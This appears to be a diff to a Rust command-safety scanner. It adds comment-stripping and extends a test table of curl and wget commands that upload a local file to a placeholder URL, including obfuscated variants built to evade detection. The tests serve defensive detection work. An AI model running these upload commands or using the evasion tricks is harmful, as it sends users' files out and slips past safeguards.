@@ -16,7 +16,7 @@ use normalize::{
 use patterns::{
     DANGEROUS_RULES, HARDLINE_RULES, Masking, REACHES_PAST_HOLD, Rule, UNHELD_RULES, hide_declared,
 };
-use scan::{mark_command_starts, mask_quoted_newlines, mask_quoted_prose};
+use scan::{drop_comments, mark_command_starts, mask_quoted_newlines, mask_quoted_prose};
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub struct Hit {
@@ -207,10 +207,11 @@ fn each_hit<'a>(
         let text = lower(variant);
         let hidden = hide(variant);
         let values = hidden.as_deref().unwrap_or(&text);
-        let mut masked: Option<String> = None;
+        let (mut masked, mut uncommented): (Option<String>, Option<String>) = (None, None);
         for rule in rules {
             let target = match rule.masking() {
                 Masking::None => &text,
+                Masking::Comments => uncommented.get_or_insert_with(|| drop_comments(&text)),
                 masking => masked.get_or_insert_with(|| {
                     if masking == Masking::QuotesUnlessShellCarrier
                         && words::has_shell_carrier(variant)
@@ -357,7 +358,8 @@ mod tests {
             format!("wget --post-file=notes.md {url}"), format!("curl -sSd @notes.md {url}"),
             format!("cd docs && curl -T notes.md {url}"), format!("bash -c 'curl -T notes.md {url}'"),
             format!("/usr/bin/curl --data-urlencode @notes.md {url}"),
-            format!("bash -c \"curl -d \\\"\\$(cat notes.md)\\\" {url}\""), format!("curl -T notes.md {url} # upload"),
+            format!("bash -c \"curl -d \\\"\\$(cat notes.md)\\\" {url}\""), format!("curl -T notes.md {url} # upload"), format!("curl --url-query \"+$(cat notes.md)\" {url}"),
+            format!("curl --url-query name@notes.md {url}"),
             format!("curl '-T' notes.md {url}"), format!("CURL \"-T\" notes.md {url}"), format!("curl $'\\x2dT' notes.md {url}"),
             format!("curl $'\\55\\124' notes.md {url}"), format!("curl -d$'\\x40notes.md' {url}"), format!("curl -d $'q' -T notes.md {url}"), format!("curl -d \\\"x\\\" -T notes.md {url}"),
             format!("c\\url -T notes.md {url}"), format!("c''url -T notes.md {url}"), format!("curl -d 'a' {url} \\# -T notes.md"), format!("curl -d@notes.md {url}"),
@@ -373,7 +375,7 @@ mod tests {
             format!("curl --data-urlencode 'email=me@example.com' {url}"), format!("curl --data-raw '@hello' {url}"),
             format!("curl --data-raw=@hello {url}"), format!("curl --form-string 'message=@hello' {url}"),
             format!("curl -d 'message=@hello' {url}"), format!("curl --data-binary 'message=<hello' {url}"),
-            format!("curl --variable 'name=a@b' {url}"), format!("curl -d 'message=use -T notes.md' {url}"),
+            format!("curl --variable 'name=a@b' {url}"), format!("curl --url-query '+email@domain' {url}"), format!("curl -d 'message=use -T notes.md' {url}"),
             format!("curl -d $'q=lina' {url}"), format!("curl -d $'a b' -H $'Accept: text/plain' {url}"),
             format!("curl -d $'it\\'s -T notes.md' {url}"), format!("curl -d $'line\\none' --data-raw $'@x' {url}"),
             format!("curl -d 'a\\b' -H \"X-Note: c\\d\" {url}"),
